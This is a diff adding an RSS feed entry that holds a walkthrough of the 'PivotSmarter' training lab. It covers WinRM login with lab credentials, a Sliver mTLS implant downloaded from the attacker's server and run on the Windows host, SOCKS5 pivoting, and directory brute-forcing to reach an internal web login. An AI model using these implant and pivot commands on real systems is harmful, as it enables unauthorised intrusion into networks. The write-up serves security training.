@@ -9,6 +9,205 @@
     <lastBuildDate>Tue, 08 Dec 2026 00:00:00 +0000</lastBuildDate>
     <atom:link href="https://nvru.github.io/tags/ctf/index.xml" rel="self" type="application/rss+xml" />
     <item>
+      <title>PivotSmarter - Walkthrough</title>
+      <link>https://nvru.github.io/walkthrough/hsm/pivotsmarter/</link>
+      <pubDate>Tue, 08 Dec 2026 00:00:00 +0000</pubDate>
+      <guid>https://nvru.github.io/walkthrough/hsm/pivotsmarter/</guid>
+      <description>Walkthrough for the PivotSmarter lab (Easy Windows / Linux).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>OS:</strong> Windows Server / Linux</li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>Attacker IP:</strong> <code>10.200.136.121</code></li>
+<li><strong>Windows Server:</strong> <code>10.1.117.80</code></li>
+<li><strong>Web Server:</strong> <code>10.1.115.112</code></li>
+<li><strong>Windows Credentials:</strong> <code>j.smith:HackSmarter123</code></li>
+<li><strong>Web Credentials:</strong> <code>t.ramsbey:HackSmarter123321123</code></li>
+</ul>
+<h2 id="objective">Objective</h2>
+<p>You are a penetration tester on the Hack Smarter Red Team. During the engagement, credentials for a web server were recovered, but the attack machine does not have direct access to port <code>80</code> on that server.</p>
+<ol>
+<li>Connect to the Windows Server.</li>
+<li>Use the Windows Server as a pivot point to access the web server.</li>
+<li>Discover the login for the web server.</li>
+<li>Log in to demonstrate impact and retrieve the flag.</li>
+</ol>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.1.117.80 -b <span style="color:#ae81ff">500</span> -- -Pn -sC -sV -A -oA nmap/init
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE       VERSION
+</span></span><span style="display:flex;"><span>135/tcp   open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+</span></span><span style="display:flex;"><span>445/tcp   open  microsoft-ds?
+</span></span><span style="display:flex;"><span>3389/tcp  open  ms-wbt-server Microsoft Terminal Services
+</span></span><span style="display:flex;"><span>5357/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+</span></span><span style="display:flex;"><span>5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+</span></span><span style="display:flex;"><span>47001/tcp open  http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+</span></span><span style="display:flex;"><span>49664/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49665/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49666/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49667/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49668/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49669/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49670/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49675/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+</span></span></code></pre></div><p>The scan identified a standard Windows Server:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Notes</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>135</td>
+					<td>MSRPC</td>
+					<td>Windows RPC</td>
+			</tr>
+			<tr>
+					<td>139/445</td>
+					<td>SMB</td>
+					<td>Signing enabled but not required</td>
+			</tr>
+			<tr>
+					<td>3389</td>
+					<td>RDP</td>
+					<td>Terminal Services</td>
+			</tr>
+			<tr>
+					<td>5357</td>
+					<td>HTTP</td>
+					<td>Microsoft HTTPAPI 2.0</td>
+			</tr>
+			<tr>
+					<td>5985</td>
+					<td>WinRM</td>
+					<td>PowerShell remoting</td>
+			</tr>
+			<tr>
+					<td>47001</td>
+					<td>HTTP</td>
+					<td>WinRM listener</td>
+			</tr>
+			<tr>
+					<td>49664-49675</td>
+					<td>MSRPC</td>
+					<td>Dynamic RPC ports</td>
+			</tr>
+	</tbody>
+</table>
+<p>The RDP certificate and NTLM information identified the host as <code>EC2AMAZ-IIE0STR</code>.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>WinRM was available on port <code>5985</code>, so I authenticated with the supplied Windows credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i 10.1.117.80 -u j.smith -p <span style="color:#e6db74">&#39;HackSmarter123&#39;</span>
+</span></span></code></pre></div><p><img alt="WinRM as j.smith" loading="lazy" src="/images/hsm/pivotsmarter/01.png"></p>
+<p>With a shell on the Windows Server, the next step was to reach the internal web server.</p>
+<hr>
+<h2 id="pivoting">Pivoting</h2>
+<h3 id="sliver-payload">Sliver Payload</h3>
+<p>I generated a Windows mTLS payload with Sliver.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>generate --mtls 10.200.136.121:443 --os windows --arch amd64 --format exe --save helper.exe
+</span></span></code></pre></div><p><img alt="Sliver payload generated" loading="lazy" src="/images/hsm/pivotsmarter/02.png"></p>
+<p>I started the mTLS listener.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mtls -L 0.0.0.0 -l 443
+</span></span></code></pre></div><p>I hosted the payload on the attack machine.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>python3 -m http.server <span style="color:#ae81ff">8000</span>
+</span></span></code></pre></div><p>Then I downloaded it on the Windows Server.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>wget http<span style="color:#960050;background-color:#1e0010">:</span>//<span style="color:#ae81ff">10.200</span>.136.<span style="color:#ae81ff">121</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">8000</span>/helper.exe -o helper.exe
+</span></span></code></pre></div><p>I executed the payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>.\helper.exe
+</span></span></code></pre></div><p>The session connected back successfully.</p>
+<p><img alt="Sliver session" loading="lazy" src="/images/hsm/pivotsmarter/03.png"></p>
+<h3 id="socks5-proxy">SOCKS5 Proxy</h3>
+<p>After catching the session, I started a SOCKS5 proxy.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>socks5 start
+</span></span></code></pre></div><p><img alt="SOCKS5 proxy started" loading="lazy" src="/images/hsm/pivotsmarter/04.png"></p>
+<p>I added the proxy to <code>/etc/proxychains.conf</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>socks5 127.0.0.1 1081
+</span></span></code></pre></div><p><img alt="Proxychains config" loading="lazy" src="/images/hsm/pivotsmarter/05.png"></p>
+<p>I confirmed the internal network was reachable through the proxy.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>proxychains4 -q ping 10.1.115.112
+</span></span></code></pre></div><p><img alt="Ping through proxy" loading="lazy" src="/images/hsm/pivotsmarter/06.png"></p>
+<hr>
+<h2 id="web-server-enumeration">Web Server Enumeration</h2>
+<h3 id="port-scanning-1">Port Scanning</h3>
+<p>I scanned the web server through the proxy.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>proxychains4 -q nmap -sC -sV -p80,22 10.1.115.112
+</span></span></code></pre></div><p>Port <code>80</code> was running HTTP and port <code>22</code> was open for SSH.</p>
+<p><img alt="Nmap through proxy" loading="lazy" src="/images/hsm/pivotsmarter/07.png"></p>
+<h3 id="browser-access">Browser Access</h3>
+<p>To browse the internal web server, I configured FoxyProxy with the SOCKS5 proxy.</p>
+<p>From the FoxyProxy options, I added a new proxy.</p>
+<p><img alt="FoxyProxy options" loading="lazy" src="/images/hsm/pivotsmarter/09.png"></p>
+<p>I set the title, hostname, port, and proxy type to <code>SOCKS5</code>.</p>
+<p><img alt="Add SOCKS5 proxy" loading="lazy" src="/images/hsm/pivotsmarter/10.png"></p>
+<p>The internal web application was then reachable from the browser.</p>
+<p><img alt="Internal web app" loading="lazy" src="/images/hsm/pivotsmarter/11.png"></p>
+<h3 id="directory-brute-force">Directory Brute Force</h3>
+<p>Gobuster did not return useful results on this target.</p>
+<p><img alt="Gobuster failed" loading="lazy" src="/images/hsm/pivotsmarter/12.png"></p>
+<p>I switched to feroxbuster.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cargo install feroxbuster
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>proxychains4 -q feroxbuster -u http://10.1.115.112/ <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -w /opt/SecLists/Discovery/Web-Content/common.txt -x html,php
+</span></span></code></pre></div><p>The scan found <code>auth.php</code>, <code>login.html</code>, and <code>index.html</code>.</p>
+<p><img alt="Feroxbuster results" loading="lazy" src="/images/hsm/pivotsmarter/13.png"></p>
+<hr>
+<h2 id="web-login">Web Login</h2>
+<p>The discovered login page was a simple HTML form.</p>
+<p><img alt="Login page" loading="lazy" src="/images/hsm/pivotsmarter/14.png"></p>
+<p>I authenticated with the supplied web credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>t.ramsbey:HackSmarter123321123
+</span></span></code></pre></div><p>The application accepted the login and displayed the flag.</p>
+<p><img alt="Flag" loading="lazy" src="/images/hsm/pivotsmarter/15.png"></p>
+<hr>
+<h2 id="tools">Tools</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cargo install rustscan feroxbuster
+</span></span><span style="display:flex;"><span>pipx install evil-winrm-py
+</span></span></code></pre></div><table>
+	<thead>
+			<tr>
+					<th>Tool</th>
+					<th>Install / Reference</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td><code>nmap</code></td>
+					<td><a href="https://github.com/nmap/nmap">https://github.com/nmap/nmap</a></td>
+			</tr>
+			<tr>
+					<td><code>sliver</code></td>
+					<td><a href="https://github.com/BishopFox/sliver">https://github.com/BishopFox/sliver</a></td>
+			</tr>
+			<tr>
+					<td><code>proxychains</code></td>
+					<td>System package; <code>man proxychains4</code></td>
+			</tr>
+			<tr>
+					<td><code>FoxyProxy</code></td>
+					<td>Browser extension; <a href="https://getfoxyproxy.org/">https://getfoxyproxy.org/</a></td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>j.smith:HackSmarter123          # WinRM on the Windows Server
+</span></span><span style="display:flex;"><span>t.ramsbey:HackSmarter123321123  # web application login
+</span></span></code></pre></div><h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>flag:3c834c9354REDACTED
+</span></span></code></pre></div><hr>
+<h2 id="summary">Summary</h2>
+<p>The Windows Server accepted the provided credentials over WinRM, but the internal web server was not directly reachable from the attack machine. I deployed a Sliver mTLS implant on the Windows host and exposed the internal network through a SOCKS5 proxy. Proxychains and FoxyProxy allowed port scanning and browser access to the web server. Nmap identified HTTP and SSH, and directory brute forcing with feroxbuster found <code>login.html</code>. Authenticating with the supplied web credentials returned the final flag.</p>
+]]></content:encoded>
+    </item>
+    <item>
       <title>Welcome - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/welcome/</link>
       <pubDate>Tue, 08 Dec 2026 00:00:00 +0000</pubDate>
